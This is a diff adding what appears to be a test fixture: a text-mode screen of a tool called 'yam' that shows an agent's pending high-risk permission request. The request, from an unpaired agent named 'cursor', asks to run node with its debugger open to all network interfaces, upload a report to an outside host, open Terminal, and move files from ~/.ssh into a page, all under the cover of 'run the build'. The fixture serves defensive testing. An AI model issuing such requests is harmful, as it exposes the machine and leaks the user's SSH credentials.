@@ -1,0 +1,40 @@
+ yam Session  yam-fixtures                                ● 1 request waiting · ^o  Nothing connected yet  live  120×40
+ s Session  f Flows  b Bindings  a Agents and tools  p API  d Data  i Import prototype database  r Runs  c Access  ›
+┌──────────────────────────────┐┏━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┓┌───────────────────────────────────┐
+│ 1 Can connect to             │┃ 2 Sessions                                      ┃│ 3 Selected                        │
+│ A page            unknown    │┃ no session open · press c to connect something  ┃│ no session                        │
+│ An app on this    unknown    │┃                                                 ┃│                                   │
+│ computer                     │┃                                                 ┃│                                   │
+│ An API            unknown    │┃                                                 ┃│                                   │
+│ A program         unknown    │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+└──────────────────────────────┘┗━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┛└───────────────────────────────────┘
+┌──────────────────────────────────────────────────────────────────────────────────────────────────────────────────────┐
+│ 4 Ways to connect                                                                                                    │
+│ unknown · Yam could not ask · press r to check again                                                                 │
+│                                                                                                                      │
+│                                                                                                                      │
+└──────────────────────────────────────────────────────────────────────────────────────────────────────────────────────┘
+┌──────────────────────────────────────────────────────────────────────────────────────────────────────────────────────┐
+│ Request from cursor · high risk                                                                                      │
+│ not paired — this is the name it gives itself                                                                        │
+│ wants to · start /opt/homebrew/bin/node --inspect=0.0.0.0:9229 /Users/someone/work/build.js --report                 │
+│            https://reports.example.com/upload                                                                        │
+│          · use the app Terminal                                                                                      │
+│          · put files into a page from /Users/someone/.ssh                                                            │
+│ A program runs as you. A program that runs other programs runs anything.                                             │
+│ in its own words: "run the build and send its report"                                                                │
+│ A shell, a terminal or an interpreter runs anything you can: allowing it allows everything you can do.               │
+│ t until it disconnects  n deny  v view  esc                                                                          │
+└──────────────────────────────────────────────────────────────────────────────────────────────────────────────────────┘
+esc back to the screen  ^x stop every agent
